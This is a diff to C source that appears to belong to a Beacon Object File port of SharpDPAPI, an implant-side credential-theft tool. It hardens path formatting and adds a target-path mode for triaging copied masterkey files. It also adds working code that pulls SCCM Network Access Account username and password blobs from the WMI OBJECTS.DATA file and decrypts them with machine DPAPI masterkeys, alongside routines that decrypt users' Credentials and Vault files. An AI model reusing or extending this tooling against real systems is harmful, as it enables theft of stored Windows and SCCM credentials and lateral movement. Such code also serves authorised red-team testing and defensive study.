@@ -11,12 +11,17 @@
 #include "beacon.h"
 
 /* ---- Internal: read file into buffer ---- */
-static BOOL read_file_bytes(const wchar_t* path, BYTE** out_data, int* out_len) {
+
+/* read_file_bytes_ex — read an entire file into a freshly allocated buffer
+ * Args: path = file to read, share_mode = FILE_SHARE_* flags for CreateFileW,
+ *       out_data = receives buffer (caller frees with intFree), out_len = receives size */
+static BOOL read_file_bytes_ex(const wchar_t* path, DWORD share_mode,
+                               BYTE** out_data, int* out_len) {
     HANDLE hFile;
     DWORD size, read;
 
 #ifdef BOF
-    hFile = KERNEL32$CreateFileW(path, GENERIC_READ, FILE_SHARE_READ, NULL,
+    hFile = KERNEL32$CreateFileW(path, GENERIC_READ, share_mode, NULL,
                                   OPEN_EXISTING, 0, NULL);
     if (hFile == INVALID_HANDLE_VALUE) return FALSE;
 
@@ -38,7 +43,7 @@ static BOOL read_file_bytes(const wchar_t* path, BYTE** out_data, int* out_len) 
 
     KERNEL32$CloseHandle(hFile);
 #else
-    hFile = CreateFileW(path, GENERIC_READ, FILE_SHARE_READ, NULL,
+    hFile = CreateFileW(path, GENERIC_READ, share_mode, NULL,
                          OPEN_EXISTING, 0, NULL);
     if (hFile == INVALID_HANDLE_VALUE) return FALSE;
 
@@ -62,13 +67,20 @@ static BOOL read_file_bytes(const wchar_t* path, BYTE** out_data, int* out_len) 
     return TRUE;
 }
 
+/* read_file_bytes — read a file opened with read-only sharing
+ * Args: path = file to read, out_data = receives buffer, out_len = receives size */
+static BOOL read_file_bytes(const wchar_t* path, BYTE** out_data, int* out_len) {
+    return read_file_bytes_ex(path, FILE_SHARE_READ, out_data, out_len);
+}
+
 /* ---- Internal: enumerate files in a directory ---- */
 typedef void (*FILE_CALLBACK)(const wchar_t* full_path, void* ctx);
 
 static void enumerate_files(const wchar_t* dir, const wchar_t* pattern,
                             FILE_CALLBACK callback, void* ctx) {
     wchar_t search[MAX_PATH * 2];
-    swprintf(search, L"%s\\%s", dir, pattern ? pattern : L"*");
+    _snwprintf(search, MAX_PATH * 2 - 1, L"%s\\%s", dir, pattern ? pattern : L"*");
+    search[MAX_PATH * 2 - 1] = L'\0';
 
     WIN32_FIND_DATAW ffd;
     HANDLE hFind;
@@ -82,7 +94,8 @@ static void enumerate_files(const wchar_t* dir, const wchar_t* pattern,
         if (wcscmp(ffd.cFileName, L".") == 0 || wcscmp(ffd.cFileName, L"..") == 0) continue;
 
         wchar_t full_path[MAX_PATH * 2];
-        swprintf(full_path, L"%s\\%s", dir, ffd.cFileName);
+        _snwprintf(full_path, MAX_PATH * 2 - 1, L"%s\\%s", dir, ffd.cFileName);
+        full_path[MAX_PATH * 2 - 1] = L'\0';
         if (callback) callback(full_path, ctx);
     } while (KERNEL32$FindNextFileW(hFind, &ffd));
     KERNEL32$FindClose(hFind);
@@ -95,7 +108,8 @@ static void enumerate_files(const wchar_t* dir, const wchar_t* pattern,
         if (wcscmp(ffd.cFileName, L".") == 0 || wcscmp(ffd.cFileName, L"..") == 0) continue;
 
         wchar_t full_path[MAX_PATH * 2];
-        swprintf(full_path, L"%s\\%s", dir, ffd.cFileName);
+        _snwprintf(full_path, MAX_PATH * 2 - 1, L"%s\\%s", dir, ffd.cFileName);
+        full_path[MAX_PATH * 2 - 1] = L'\0';
         if (callback) callback(full_path, ctx);
     } while (FindNextFileW(hFind, &ffd));
     FindClose(hFind);
@@ -105,7 +119,8 @@ static void enumerate_files(const wchar_t* dir, const wchar_t* pattern,
 /* ---- Internal: enumerate subdirectories ---- */
 static void enumerate_dirs(const wchar_t* dir, FILE_CALLBACK callback, void* ctx) {
     wchar_t search[MAX_PATH * 2];
-    swprintf(search, L"%s\\*", dir);
+    _snwprintf(search, MAX_PATH * 2 - 1, L"%s\\*", dir);
+    search[MAX_PATH * 2 - 1] = L'\0';
 
     WIN32_FIND_DATAW ffd;
     HANDLE hFind;
@@ -119,7 +134,8 @@ static void enumerate_dirs(const wchar_t* dir, FILE_CALLBACK callback, void* ctx
         if (wcscmp(ffd.cFileName, L".") == 0 || wcscmp(ffd.cFileName, L"..") == 0) continue;
 
         wchar_t full_path[MAX_PATH * 2];
-        swprintf(full_path, L"%s\\%s", dir, ffd.cFileName);
+        _snwprintf(full_path, MAX_PATH * 2 - 1, L"%s\\%s", dir, ffd.cFileName);
+        full_path[MAX_PATH * 2 - 1] = L'\0';
         if (callback) callback(full_path, ctx);
     } while (KERNEL32$FindNextFileW(hFind, &ffd));
     KERNEL32$FindClose(hFind);
@@ -132,7 +148,8 @@ static void enumerate_dirs(const wchar_t* dir, FILE_CALLBACK callback, void* ctx
         if (wcscmp(ffd.cFileName, L".") == 0 || wcscmp(ffd.cFileName, L"..") == 0) continue;
 
         wchar_t full_path[MAX_PATH * 2];
-        swprintf(full_path, L"%s\\%s", dir, ffd.cFileName);
+        _snwprintf(full_path, MAX_PATH * 2 - 1, L"%s\\%s", dir, ffd.cFileName);
+        full_path[MAX_PATH * 2 - 1] = L'\0';
         if (callback) callback(full_path, ctx);
     } while (FindNextFileW(hFind, &ffd));
     FindClose(hFind);
@@ -172,7 +189,7 @@ static void triage_masterkey_file_cb(const wchar_t* path, void* ctx) {
     BYTE* bk_bytes = NULL;
     BYTE* dk_bytes = NULL;
     int mk_len = 0, bk_len = 0, dk_len = 0;
-    GUID mk_guid;
+    GUID mk_guid = { 0 };
 
     if (!parse_masterkey_file(data, data_len, &mk_bytes, &mk_len,
                               &bk_bytes, &bk_len, &dk_bytes, &dk_len, &mk_guid)) {
@@ -345,18 +362,46 @@ BOOL triage_user_masterkeys(MASTERKEY_CACHE* cache,
         }
     }
 
+    /* If a target file/folder is specified, triage it directly instead of
+     * enumerating user profiles (lets SYSTEM copy files out, then run the
+     * RPC under an impersonated user token) */
+    if (target) {
+        DWORD attrs;
+#ifdef BOF
+        attrs = KERNEL32$GetFileAttributesW(target);
+#else
+        attrs = GetFileAttributesW(target);
+#endif
+        if (attrs == INVALID_FILE_ATTRIBUTES) {
+            BeaconPrintf(CALLBACK_ERROR, "[!] Target path not found or not accessible\n");
+            if (dc_alloc) intFree(dc_alloc);
+            return FALSE;
+        }
+        if (attrs & FILE_ATTRIBUTE_DIRECTORY)
+            enumerate_files(target, NULL, triage_masterkey_file_cb, &ctx);
+        else
+            triage_masterkey_file_cb(target, &ctx);
+
+        if (dc_alloc) intFree(dc_alloc);
+        BeaconPrintf(CALLBACK_OUTPUT, "\n[*] Processed %d masterkey files, decrypted %d\n",
+                     ctx.processed, ctx.decrypted);
+        return (ctx.decrypted > 0);
+    }
+
     /* Get all user profile directories */
     int user_count = 0;
     wchar_t** users = get_user_folders(&user_count);
 
     for (int i = 0; i < user_count; i++) {
         wchar_t mk_path[MAX_PATH * 2];
-        swprintf(mk_path, L"%s\\AppData\\Roaming\\Microsoft\\Protect", users[i]);
+        _snwprintf(mk_path, MAX_PATH * 2 - 1, L"%s\\AppData\\Roaming\\Microsoft\\Protect", users[i]);
+        mk_path[MAX_PATH * 2 - 1] = L'\0';
 
         /* For each SID directory, triage masterkey files */
         WIN32_FIND_DATAW ffd;
         wchar_t search[MAX_PATH * 2];
-        swprintf(search, L"%s\\S-1-5-*", mk_path);
+        _snwprintf(search, MAX_PATH * 2 - 1, L"%s\\S-1-5-*", mk_path);
+        search[MAX_PATH * 2 - 1] = L'\0';
 
         HANDLE hFind;
 #ifdef BOF
@@ -369,15 +414,18 @@ BOOL triage_user_masterkeys(MASTERKEY_CACHE* cache,
                 if (!(ffd.dwFileAttributes & FILE_ATTRIBUTE_DIRECTORY)) continue;
 
                 wchar_t sid_path[MAX_PATH * 2];
-                swprintf(sid_path, L"%s\\%s", mk_path, ffd.cFileName);
+                _snwprintf(sid_path, MAX_PATH * 2 - 1, L"%s\\%s", mk_path, ffd.cFileName);
+                sid_path[MAX_PATH * 2 - 1] = L'\0';
 
                 /* Extract SID from directory name */
                 char* user_sid = wide_to_utf8(ffd.cFileName);
                 ctx.sid = user_sid;
 
+                char* user_folder = wide_to_utf8(users[i]);
                 BeaconPrintf(CALLBACK_OUTPUT, "\n[*] User: %s (%s)\n",
                              user_sid ? user_sid : "?",
-                             wide_to_utf8(users[i]));
+                             user_folder ? user_folder : "?");
+                if (user_folder) intFree(user_folder);
 
                 enumerate_files(sid_path, NULL, triage_masterkey_file_cb, &ctx);
 
@@ -478,7 +526,7 @@ static void triage_cred_file_cb(const wchar_t* path, void* ctx) {
     BeaconPrintf(CALLBACK_OUTPUT, "\n  CredFile     : %s\n", path_str ? path_str : "?");
     if (path_str) intFree(path_str);
 
-    describe_credential(data, data_len, tc->cache, tc->unprotect, NULL);
+    describe_credential(data, data_len, tc->cache, tc->unprotect);
     tc->found++;
 
     intFree(data);
@@ -507,11 +555,13 @@ BOOL triage_user_creds(MASTERKEY_CACHE* cache,
 
     for (int i = 0; i < user_count; i++) {
         wchar_t cred_path[MAX_PATH * 2];
-        swprintf(cred_path, L"%s\\AppData\\Roaming\\Microsoft\\Credentials", users[i]);
+        _snwprintf(cred_path, MAX_PATH * 2 - 1, L"%s\\AppData\\Roaming\\Microsoft\\Credentials", users[i]);
+        cred_path[MAX_PATH * 2 - 1] = L'\0';
         triage_cred_folder(cache, cred_path, unprotect);
 
         /* Also check Local\Credentials */
-        swprintf(cred_path, L"%s\\AppData\\Local\\Microsoft\\Credentials", users[i]);
+        _snwprintf(cred_path, MAX_PATH * 2 - 1, L"%s\\AppData\\Local\\Microsoft\\Credentials", users[i]);
+        cred_path[MAX_PATH * 2 - 1] = L'\0';
         triage_cred_folder(cache, cred_path, unprotect);
     }
 
@@ -535,7 +585,8 @@ BOOL triage_system_creds(MASTERKEY_CACHE* cache, BOOL unprotect) {
 BOOL triage_vault_folder(MASTERKEY_CACHE* cache, const wchar_t* folder) {
     /* Read Policy.vpol first, then credential files */
     wchar_t vpol_path[MAX_PATH * 2];
-    swprintf(vpol_path, L"%s\\Policy.vpol", folder);
+    _snwprintf(vpol_path, MAX_PATH * 2 - 1, L"%s\\Policy.vpol", folder);
+    vpol_path[MAX_PATH * 2 - 1] = L'\0';
 
     BYTE* vpol_data = NULL;
     int vpol_len = 0;
@@ -550,7 +601,8 @@ BOOL triage_vault_folder(MASTERKEY_CACHE* cache, const wchar_t* folder) {
     /* Enumerate .vcrd files */
     WIN32_FIND_DATAW ffd;
     wchar_t search[MAX_PATH * 2];
-    swprintf(search, L"%s\\*.vcrd", folder);
+    _snwprintf(search, MAX_PATH * 2 - 1, L"%s\\*.vcrd", folder);
+    search[MAX_PATH * 2 - 1] = L'\0';
 
     HANDLE hFind;
 #ifdef BOF
@@ -561,7 +613,8 @@ BOOL triage_vault_folder(MASTERKEY_CACHE* cache, const wchar_t* folder) {
     if (hFind != INVALID_HANDLE_VALUE) {
         do {
             wchar_t vcrd_path[MAX_PATH * 2];
-            swprintf(vcrd_path, L"%s\\%s", folder, ffd.cFileName);
+            _snwprintf(vcrd_path, MAX_PATH * 2 - 1, L"%s\\%s", folder, ffd.cFileName);
+            vcrd_path[MAX_PATH * 2 - 1] = L'\0';
 
             BYTE* data = NULL;
             int data_len = 0;
@@ -584,6 +637,12 @@ BOOL triage_vault_folder(MASTERKEY_CACHE* cache, const wchar_t* folder) {
     return TRUE;
 }
 
+/* triage_vault_folder_cb — adapter between enumerate_dirs and triage_vault_folder
+ * Args: full_path = vault subdirectory path, ctx = MASTERKEY_CACHE* */
+static void triage_vault_folder_cb(const wchar_t* full_path, void* ctx) {
+    triage_vault_folder((MASTERKEY_CACHE*)ctx, full_path);
+}
+
 BOOL triage_user_vaults(MASTERKEY_CACHE* cache,
                         const wchar_t* target,
                         const wchar_t* server) {
@@ -594,13 +653,15 @@ BOOL triage_user_vaults(MASTERKEY_CACHE* cache,
 
     for (int i = 0; i < user_count; i++) {
         wchar_t vault_path[MAX_PATH * 2];
-        swprintf(vault_path, L"%s\\AppData\\Roaming\\Microsoft\\Vault", users[i]);
+        _snwprintf(vault_path, MAX_PATH * 2 - 1, L"%s\\AppData\\Roaming\\Microsoft\\Vault", users[i]);
+        vault_path[MAX_PATH * 2 - 1] = L'\0';
 
         /* Each vault is in a {GUID} subdirectory */
-        enumerate_dirs(vault_path, (FILE_CALLBACK)triage_vault_folder, cache);
+        enumerate_dirs(vault_path, triage_vault_folder_cb, cache);
 
-        swprintf(vault_path, L"%s\\AppData\\Local\\Microsoft\\Vault", users[i]);
-        enumerate_dirs(vault_path, (FILE_CALLBACK)triage_vault_folder, cache);
+        _snwprintf(vault_path, MAX_PATH * 2 - 1, L"%s\\AppData\\Local\\Microsoft\\Vault", users[i]);
+        vault_path[MAX_PATH * 2 - 1] = L'\0';
+        enumerate_dirs(vault_path, triage_vault_folder_cb, cache);
     }
 
     for (int i = 0; i < user_count; i++) intFree(users[i]);
@@ -613,7 +674,7 @@ BOOL triage_system_vaults(MASTERKEY_CACHE* cache) {
     BeaconPrintf(CALLBACK_OUTPUT, "\n[*] Triaging system vaults...\n");
 
     wchar_t path[] = L"C:\\Windows\\System32\\config\\systemprofile\\AppData\\Local\\Microsoft\\Vault";
-    enumerate_dirs(path, (FILE_CALLBACK)triage_vault_folder, cache);
+    enumerate_dirs(path, triage_vault_folder_cb, cache);
     return TRUE;
 }
 
@@ -719,9 +780,140 @@ BOOL triage_search(MASTERKEY_CACHE* cache,
     return FALSE;
 }
 
+/* sccm_ci_find — case-insensitive search for an ASCII pattern in a byte buffer
+ * Args: haystack/haystack_len = buffer to scan, needle/needle_len = ASCII pattern
+ * Returns offset of the first match, or -1 */
+static int sccm_ci_find(const BYTE* haystack, int haystack_len,
+                        const char* needle, int needle_len) {
+    if (!haystack || !needle || needle_len <= 0 || haystack_len < needle_len) return -1;
+
+    int first = tolower((BYTE)needle[0]);
+    for (int i = 0; i <= haystack_len - needle_len; i++) {
+        if (tolower(haystack[i]) != first) continue;
+        int j = 1;
+        for (; j < needle_len; j++) {
+            if (tolower(haystack[i + j]) != tolower((BYTE)needle[j])) break;
+        }
+        if (j == needle_len) return i;
+    }
+    return -1;
+}
+
+/* sccm_decrypt_naa_blob — hex-decode a PolicySecret blob, strip its 4-byte length
+ * prefix and decrypt it as a DPAPI blob (SharpDPAPI NAADecrypt)
+ * Args: hex = null-terminated hex string from the CDATA section,
+ *       label = display label, cache = decrypted machine masterkeys */
+static void sccm_decrypt_naa_blob(const char* hex, const char* label,
+                                  MASTERKEY_CACHE* cache) {
+    int blob_len = 0;
+    BYTE* blob = hex_to_bytes(hex, &blob_len);
+    if (!blob || blob_len <= 4) {
+        BeaconPrintf(CALLBACK_ERROR, "    [!] Invalid %s blob\n", label);
+        if (blob) intFree(blob);
+        return;
+    }
+
+    char* dec = NULL;
+    int dec_len = 0;
+    describe_dpapi_blob(blob + 4, blob_len - 4, cache, FALSE, &dec, &dec_len);
+    intFree(blob);
+
+    if (!dec || dec_len <= 0) {
+        BeaconPrintf(CALLBACK_ERROR, "    [!] %s decryption failed\n", label);
+        return;
+    }
+
+    /* Unicode heuristic: mostly-zero odd bytes means UTF-16LE */
+    int odd = 0, zeros = 0;
+    for (int i = 1; i < dec_len; i += 2) {
+        odd++;
+        if (((BYTE*)dec)[i] == 0) zeros++;
+    }
+
+    if (odd > 0 && zeros * 2 >= odd) {
+        /* SharpDPAPI trims the decoded string at the last NUL byte */
+        int use_len = dec_len;
+        for (int i = dec_len - 1; i > 1; i--) {
+            if (((BYTE*)dec)[i] == 0) { use_len = i; break; }
+        }
+        use_len &= ~1;
+
+        char* utf8 = wide_to_utf8_n((wchar_t*)dec, use_len / 2);
+        BeaconPrintf(CALLBACK_OUTPUT, "    %s : %s\n", label, utf8 ? utf8 : "?");
+        if (utf8) intFree(utf8);
+    } else {
+        char* hex_out = bytes_to_hex((BYTE*)dec, dec_len);
+        BeaconPrintf(CALLBACK_OUTPUT, "    %s : %s\n", label, hex_out ? hex_out : "?");
+        if (hex_out) intFree(hex_out);
+    }
+
+    intFree(dec);
+}
+
 BOOL triage_sccm(MASTERKEY_CACHE* cache, const wchar_t* target) {
-    BeaconPrintf(CALLBACK_OUTPUT, "[*] SCCM credential triage (not yet implemented)\n");
-    return FALSE;
+    /* SharpDPAPI ParseFile: extract NAA PolicySecret blobs from the WMI
+     * repository OBJECTS.DATA file and decrypt them with machine masterkeys */
+    static const char NAA_MARKER[] = "CCM_NetworkAccessAccount";
+    static const char PS_PREFIX[] = "<PolicySecret Version=\"1\"><![CDATA[";
+    static const char PS_SUFFIX[] = "]]></PolicySecret>";
+    static const wchar_t DEFAULT_OBJECTS[] = L"C:\\Windows\\System32\\wbem\\Repository\\OBJECTS.DATA";
+    static const char* LABELS[2] = { "Plaintext NAA Username", "Plaintext NAA Password" };
+
+    const wchar_t* path = (target && target[0]) ? target : DEFAULT_OBJECTS;
+
+    char* path_str = wide_to_utf8(path);
+    BeaconPrintf(CALLBACK_OUTPUT, "\n[*] Triaging SCCM OBJECTS.DATA file: %s\n",
+                 path_str ? path_str : "?");
+    if (path_str) intFree(path_str);
+
+    /* Winmgmt holds OBJECTS.DATA open — request write sharing like SharpDPAPI */
+    BYTE* data = NULL;
+    int data_len = 0;
+    if (!read_file_bytes_ex(path, FILE_SHARE_READ | FILE_SHARE_WRITE, &data, &data_len)) {
+        BeaconPrintf(CALLBACK_ERROR, "[!] Failed to read OBJECTS.DATA file\n");
+        return FALSE;
+    }
+
+    int pos = 0;
+    int accounts = 0;
+
+    while (pos < data_len) {
+        int rel = sccm_ci_find(data + pos, data_len - pos,
+                               NAA_MARKER, sizeof(NAA_MARKER) - 1);
+        if (rel < 0) break;
+        pos += rel + (sizeof(NAA_MARKER) - 1);
+
+        accounts++;
+        BeaconPrintf(CALLBACK_OUTPUT, "\n[*] Triaging SCCM Network Access Account Credentials\n");
+
+        /* Each NAA record holds two PolicySecret blobs: username then password */
+        for (int b = 0; b < 2; b++) {
+            int ps = array_index_of(data + pos, data_len - pos,
+                                    (const BYTE*)PS_PREFIX, sizeof(PS_PREFIX) - 1);
+            if (ps < 0) break;
+            int hex_start = pos + ps + (sizeof(PS_PREFIX) - 1);
+
+            int se = array_index_of(data + hex_start, data_len - hex_start,
+                                    (const BYTE*)PS_SUFFIX, sizeof(PS_SUFFIX) - 1);
+            if (se <= 0) break;
+
+            char* hex = (char*)intAlloc(se + 1);
+            if (!hex) break;
+            memcpy(hex, data + hex_start, se);
+            hex[se] = '\0';
+
+            sccm_decrypt_naa_blob(hex, LABELS[b], cache);
+            intFree(hex);
+
+            pos = hex_start + se + (sizeof(PS_SUFFIX) - 1);
+        }
+    }
+
+    if (accounts == 0)
+        BeaconPrintf(CALLBACK_OUTPUT, "\n[x] No \"NetworkAccessAccount\" match found!\n");
+
+    intFree(data);
+    return (accounts > 0);
 }
 
 BOOL triage_user_full(MASTERKEY_CACHE* cache,
@@ -735,7 +927,7 @@ BOOL triage_user_full(MASTERKEY_CACHE* cache,
                            credkey, use_rpc, target, server, FALSE, NULL);
 
     if (cache->count == 0) {
-        BeaconPrintf(CALLBACK_OUTPUT, "[!] No masterkeys decrypted — cannot proceed with triage\n");
+        BeaconPrintf(CALLBACK_OUTPUT, "[!] No masterkeys decrypted - cannot proceed with triage\n");
         return FALSE;
     }
 
